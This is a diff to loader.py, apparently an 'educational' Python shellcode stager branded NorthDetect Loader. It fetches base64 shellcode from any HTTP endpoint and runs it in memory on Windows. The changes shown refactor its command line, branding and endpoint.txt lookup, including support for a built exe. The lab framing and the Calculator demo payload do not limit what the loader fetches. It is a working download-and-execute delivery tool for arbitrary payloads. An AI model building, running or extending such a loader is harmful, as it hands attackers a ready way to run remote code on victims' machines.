@@ -4,12 +4,11 @@
 Utbildningsverktyg för isolerad labbmiljö. Det här programmet är hela loadern.
 Med biblioteket requests gör den en GET mot en godtycklig endpoint, läser fältet
 "payload" i JSON-svaret som base64 och kör bytena i det egna minnet på Windows.
+Demolasten, som endpoint_server.py serverar, öppnar Kalkylatorn och gör ingenting
+annat. Loadern startar inget program själv: Kalkylatorn kommer från shellcoden.
 
     python loader.py http://127.0.0.1:8000/payload   adressen som argument
     python loader.py                                adressen ur endpoint.txt bredvid
-
-endpoint_server.py är en färdig endpoint som serverar demolasten, som öppnar
-Kalkylatorn. Kör den på den adress som står ovan.
 """
 
 from __future__ import annotations
@@ -23,12 +22,20 @@ from pathlib import Path
 
 import requests
 
-__version__ = "0.2.0"
+from identity import VERSION, MenuFormatter, banner, help_text, report
 
-ENDPOINT_FILE = Path(__file__).resolve().with_name("endpoint.txt")
+ABOUT = ("NorthDetect Loader is a loader for education, security research and lab testing "
+         "with written permission. It fetches shellcode from a REST endpoint of any address "
+         "with the library requests: the endpoint answers with JSON, and the loader runs the "
+         "bytes in its own memory on 64-bit Windows. The demo payload opens Calculator and "
+         "nothing else.")
+EXAMPLES = ("examples:\n"
+            "  python loader.py http://127.0.0.1:8000/payload   # the address as the argument\n"
+            "  python loader.py                                 # the first line of endpoint.txt "
+            "next to loader.py")
 TIMEOUT = (5, 10)  # sekunder: anslutningen, sedan svaret
 
-# Minnesstegen på Windows, samma värden som i src/decoy_loader.c.
+# Minnesstegen på Windows.
 MEM_COMMIT, MEM_RESERVE, MEM_RELEASE = 0x1000, 0x2000, 0x8000
 PAGE_READWRITE, PAGE_EXECUTE_READ = 0x04, 0x20
 INFINITE = 0xFFFFFFFF
@@ -38,17 +45,24 @@ class LoaderError(Exception):
     """Ett fel som användaren kan rätta till. Meddelandet är hela förklaringen."""
 
 
+def endpoint_file() -> Path:
+    """endpoint.txt bredvid programmet: loader.py, eller exe-filen när loadern är byggd."""
+    program = sys.executable if getattr(sys, "frozen", False) else __file__
+    return Path(program).resolve().with_name("endpoint.txt")
+
+
 def endpoint_address(argument: str | None) -> str:
     """Endpointens adress: argumentet, annars första raden i endpoint.txt."""
     if argument:
         return argument
+    path = endpoint_file()
     try:
-        text = ENDPOINT_FILE.read_text(encoding="utf-8-sig").strip()
+        text = path.read_text(encoding="utf-8-sig").strip()
     except FileNotFoundError:
         raise LoaderError("No address: give it as the argument, or write it on one line in "
-                          f"{ENDPOINT_FILE.name} next to loader.py") from None
+                          f"{path.name} next to the program") from None
     if not text:
-        raise LoaderError(f"{ENDPOINT_FILE.name} is empty: write the address on one line")
+        raise LoaderError(f"{path.name} is empty: write the address on one line")
     return text.splitlines()[0]
 
 
@@ -130,23 +144,25 @@ def run(payload: bytes) -> int:
 
 
 def main(argv: list[str] | None = None) -> int:
-    parser = argparse.ArgumentParser(
-        description="Fetches shellcode from a REST endpoint with requests and runs it in memory.")
+    arguments = sys.argv[1:] if argv is None else argv
+    parser = argparse.ArgumentParser(description=help_text(ABOUT), epilog=EXAMPLES,
+                                     formatter_class=MenuFormatter)
     parser.add_argument("address", nargs="?",
                         help="the endpoint's http:// or https:// address; without it, the first line "
-                             "of endpoint.txt next to loader.py")
-    parser.add_argument("--version", action="version", version=f"loader.py {__version__}")
-    address = parser.parse_args(argv).address
+                             "of endpoint.txt next to the program")
+    parser.add_argument("--version", action="version", version=f"{parser.prog} {VERSION}")
+    address = parser.parse_args(arguments).address
+    print(banner())
     try:
         address = endpoint_address(address)
-        print(f"[INFO ] GET {address}")
+        report("info", f"GET {address}")
         payload = fetch(address)
-        print(f"[ OK  ] Payload from the endpoint: {len(payload)} bytes")
+        report("ok", f"Payload from the endpoint: {len(payload)} bytes")
         code = run(payload)
     except (LoaderError, OSError) as error:
-        print(f"[FAIL ] {error}", file=sys.stderr)
+        report("fail", str(error))
         return 1
-    print(f"[ OK  ] The payload thread has ended with code {code}")
+    report("ok", f"The payload thread has ended with code {code}")
     return 0
 
 
